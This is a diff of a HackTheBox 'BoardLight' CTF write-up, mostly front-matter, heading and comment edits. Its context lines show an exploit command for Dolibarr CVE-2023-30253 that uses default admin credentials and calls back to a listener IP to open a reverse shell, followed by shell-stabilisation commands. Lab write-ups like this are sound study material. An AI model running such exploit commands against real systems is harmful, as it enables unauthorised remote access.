@@ -1,9 +1,22 @@
-﻿---
+---
 description: >-
-  BoardLight HackTheBox Easy Linux machine writeup covering Subdomain
-  enumeration, Dolibarr 17.0.0 exploitation - CVE-2023-30253, information
-  leakage (User Pivoting), and Enlightenment SUID Binary explo
+  BoardLight HackTheBox Easy Linux machine writeup covering Subdomain Enumeration, Dolibarr
+  17.0.0 Exploitation - CVE-2023-30253, Information Leakage (User Pivoting), Enlightenment
+  SUID Binary Exploitation (Privilege Escalation), with practical enumeration, exploitation,
+  foothold, and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - boardlight
+  - subdomain-enumeration
+  - dolibarr-17-0-0-exploitation-cve-2023-30253
+  - information-leakage-user-pivoting
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +32,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -34,10 +47,10 @@ layout:
 * Subdomain Enumeration
 * Dolibarr 17.0.0 Exploitation - CVE-2023-30253
 * Information Leakage (User Pivoting)
-* Enlightenment SUID Binary Exploitation /[Privilege Escalation]
+* Enlightenment SUID Binary Exploitation (Privilege Escalation)
 {% endhint %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -193,7 +206,7 @@ python3 exploit.py --url http://crm.board.htb -u admin -p admin -r 10.10.14.47 4
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
